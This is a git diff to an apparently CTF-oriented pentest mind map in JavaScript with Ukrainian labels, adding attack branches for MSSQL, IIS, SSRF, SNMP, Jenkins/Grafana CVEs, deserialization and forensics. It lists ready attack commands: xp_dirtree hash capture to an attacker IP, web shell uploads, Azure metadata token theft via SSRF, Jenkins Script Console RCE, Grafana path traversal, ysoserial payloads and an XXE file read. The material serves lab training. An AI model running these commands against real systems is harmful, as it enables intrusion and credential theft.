@@ -164,7 +164,7 @@ const N={
     {c:'389/636/3268 → LDAP   ·   1433 → MSSQL   ·   80/443 → IIS',n:''},
    ]},
   ],
-  next:['smb','ad','winrm','rdp','mssql','web','weird']},
+  next:['smb','ad','winrm','rdp','mssql','web','weird','ssrf','snmp','webapp','deser','forensics']},
 
  smb:{tier:1,cat:'svc',kick:'Гілка',title:'SMB',tag:'445·139',sub:'enum · шари · exec',
   desc:'Головна гілка Windows. Null session, перелік шар і юзерів, RID cycling, виконання команд з кредами.',
@@ -231,16 +231,74 @@ const N={
     {c:'SELECT name FROM master.dbo.sysdatabases;',n:'бази'},
     {c:'EXEC sp_configure \'show advanced options\',1; RECONFIGURE; EXEC sp_configure \'xp_cmdshell\',1; RECONFIGURE;',n:'увімкнути xp_cmdshell'},
     {c:'EXEC xp_cmdshell \'whoami\';',n:'виконати команду ОС'},
+    {c:'EXEC xp_dirtree \'\\\\10.8.N.x\\x\';  (у себе: responder -I tun0)',n:'витягти NTLMv2-хеш сервісу → крек/relay'},
+    {c:'SELECT * FROM OPENQUERY("LINKED", \'SELECT 1\');  EXECUTE AS LOGIN=\'sa\'',n:'linked servers / impersonation → інша БД чи sysadmin'},
+    {c:'CLR assembly (якщо xp_cmdshell зрізали)',n:'альтернативний RCE: завантажити .NET-збірку'},
   ]}],
   next:['foothold','privesc']},
 
  web:{tier:1,cat:'svc',kick:'Гілка',title:'IIS / Веб',tag:':80·443',sub:'aspx · config',
-  desc:'Веб на IIS. Перебір, пошук web.config з кредами, завантаження .aspx web shell.',
+  desc:'Веб на IIS. Перебір, пошук web.config з кредами, завантаження .aspx web shell. Веб-діри (SSRF, .git, LFI, деserialізація) від ОС не залежать — дивись і відповідні гілки.',
   groups:[{h:'Enum',items:[
-    {c:'gobuster dir -u http://10.0.N0.10 -w common.txt -x aspx,asp,config,txt',n:'директорії/файли'},
+    {c:'gobuster dir -u http://10.0.N0.10 -w common.txt -x aspx,asp,config,txt,bak,zip',n:'директорії/файли'},
+    {c:'gobuster dir -u http://10.0.N0.10 -w common.txt --exclude-length 1975',n:'відсіяти сторінку-заглушку однакової довжини'},
     {c:'curl -s http://10.0.N0.10/robots.txt',n:'сховані шляхи'},
     {c:'шукай web.config / connectionStrings → креди БД',n:'часто там паролі'},
-    {c:'upload .aspx web shell (якщо дозволено)',n:'→ RCE → foothold'},
+    {c:'upload .aspx/.asax/.config web shell (обхід фільтра .aspx)',n:'→ RCE → foothold'},
+  ]},{h:'Витік коду / бекапи',items:[
+    {c:'curl -s http://10.0.N0.10/.git/HEAD → git-dumper http://10.0.N0.10/.git/ ./r',n:'IIS теж віддає .git → креди з історії'},
+    {c:'curl -s http://10.0.N0.10/web.config.bak  ·  /appsettings.json  ·  /backup.zip',n:'.bak/.old/.zip віддають код/креди'},
+    {c:'curl -s "http://10.0.N0.10/?page=..\\..\\..\\windows\\win.ini"',n:'LFI з Windows-слешем'},
+  ]}],
+  next:['foothold','ssrf','deser']},
+
+ ssrf:{tier:1,cat:'svc',kick:'Гілка',title:'SSRF',tag:'url= fetch=',sub:'дістати 127.0.0.1',
+  desc:'Параметр з URL (url=, fetch=, webhook) змушуємо стукати у внутрішні сервіси цілі — обходимо те, що слухає лише loopback. Вектор від ОС не залежить.',
+  groups:[{h:'Знайти й обійти',items:[
+    {c:'curl -s "http://10.0.N0.10/status?url=http://10.8.N.x:8000/"',n:'підніми http.server — прийшов запит = SSRF'},
+    {c:'http://[::ffff:127.0.0.1]:PORT/  ·  http://127.1/  ·  http://2130706433/',n:'обхід блек-листа 127.0.0.1'},
+    {c:'http://169.254.169.254/metadata/instance?api-version=2021-02-01 (Azure, заголовок Metadata:true)',n:'хмарні метадані/токени'},
+    {c:'netstat -ano | findstr LISTENING → порт на 127.0.0.1 як ціль SSRF',n:'внутрішня адмінка/БД'},
+  ]}],
+  next:['foothold','pivot']},
+
+ snmp:{tier:1,cat:'svc',kick:'Гілка',title:'SNMP',tag:':161/udp',sub:'public = злив',
+  desc:'Служба SNMP (community public) віддає опис системи, контакти, інколи встановлене ПЗ й облікові дані. UDP окремим сканом (-sU).',
+  groups:[{h:'Зчитати',items:[
+    {c:'sudo nmap -sU -p161 --script snmp-info,snmp-win32-software 10.0.N0.10',n:'живий SNMP + встановлене ПЗ'},
+    {c:'snmpget -v1 -c public 10.0.N0.10 sysDescr.0 sysContact.0 sysLocation.0',n:'опис/контакт — часто там креди'},
+    {c:'snmpwalk -v2c -c public 10.0.N0.10 . 2>/dev/null | grep -iE "pass|user|flag"',n:'грепай секрети'},
+    {c:'onesixtyone -c community.txt 10.0.N0.10',n:'підбір community, якщо не public'},
+  ]}],
+  next:['foothold','winrm']},
+
+ webapp:{tier:1,cat:'svc',kick:'Гілка',title:'App-сервіси (CVE)',tag:'Jenkins·Grafana',sub:'готовий RCE',
+  desc:'Jenkins/Grafana/інші продукти часто крутяться і на Windows. Упізнав по банеру → бий відомою дірою. Версію звіряй із CVE.',
+  groups:[{h:'Відомі RCE',items:[
+    {c:'curl -s -X POST "http://10.0.N0.10:8080/scriptText" --data-urlencode \'script=println "whoami".execute().text\'',n:'Jenkins Script Console → RCE'},
+    {c:'...\'script=println new File("C:/Users/Administrator/flag.txt").text\'',n:'читати файл правами сервісу'},
+    {c:'T=../../../../../../../../; curl -s --path-as-is "http://10.0.N0.10:3000/public/plugins/alertlist/${T}etc/grafana/grafana.ini"',n:'Grafana CVE-2021-43798 (8.0–8.3)'},
+    {c:'curl -s http://10.0.N0.10/actuator/env  ·  searchsploit <продукт> <версія>',n:'Spring Actuator / будь-який інший продукт'},
+  ]}],
+  next:['foothold','pivot']},
+
+ deser:{tier:1,cat:'svc',kick:'Гілка',title:'Десеріалізація',tag:'ViewState·Java',sub:'дані → код',
+  desc:'Застосунок розпаковує серіалізований об\'єкт без перевірки → RCE. На Windows найчастіше .NET ViewState (__VIEWSTATE) і Java-об\'єкти. Ознака: base64-блоб у формі/кукі.',
+  groups:[{h:'.NET / Java',items:[
+    {c:'__VIEWSTATE= великий base64 без MAC або зі злитим machineKey',n:'ознака вразливого ViewState'},
+    {c:'ysoserial.exe -p ViewState -g TextFormattingRunProperties -c "cmd" --generator=<key>',n:'ysoserial.net: payload під machineKey (з web.config)'},
+    {c:'rO0AB... у base64 = Java-об\'єкт (0xACED) → ysoserial.jar CommonsCollections5 "cmd"',n:'Java-гілка'},
+    {c:'XXE: <!DOCTYPE x [<!ENTITY e SYSTEM "file:///c:/windows/win.ini">]><x>&e;</x>',n:'XML-вхід → читання файлів'},
+  ]}],
+  next:['foothold','privesc']},
+
+ forensics:{tier:1,cat:'svc',kick:'Гілка',title:'Форензика / стего',tag:'файли·медіа',sub:'приховане в даних',
+  desc:'Частина флагів — у файлах, картинках, аудіо, образах дисків. Качай артефакт до себе (SMB/FTP/web) і колупай на Kali — не шумить у логах цілі.',
+  groups:[{h:'Рядки · метадані · стего',items:[
+    {c:'strings -n6 art | grep -iE "flag|pass|key|BEGIN"  ·  exiftool img.jpg',n:'рядки й EXIF (Artist/Comment)'},
+    {c:'binwalk -e file.bin  ·  foremost -t all -i disk.img -o out',n:'карвінг вкладеного/видаленого'},
+    {c:'tr "A-Za-z" "N-ZA-Mn-za-m" <<< "synt"   # ROT13  ·  base64 -d  ·  xxd -r -p',n:'швидкі кодування'},
+    {c:'sox audio.wav -n spectrogram -o s.png  ·  steghide/zsteg/stegseek',n:'аудіо/зображення стего'},
   ]}],
   next:['foothold']},
 
@@ -396,7 +454,9 @@ const N={
 
 const EDGES=[
  ['entry','smb'],['entry','ad'],['entry','winrm'],['entry','rdp'],['entry','mssql'],['entry','web'],['entry','weird'],
+ ['entry','ssrf'],['entry','snmp'],['entry','webapp'],['entry','deser'],['entry','forensics'],
  ['smb','foothold'],['ad','foothold'],['winrm','foothold'],['rdp','foothold'],['mssql','foothold'],['web','foothold'],['weird','foothold'],
+ ['ssrf','foothold'],['snmp','foothold'],['webapp','foothold'],['deser','foothold'],['forensics','foothold'],
  ['foothold','pivot'],['pivot','privesc'],
  ['privesc','king'],['privesc','patch'],['privesc','monitor'],
 ];
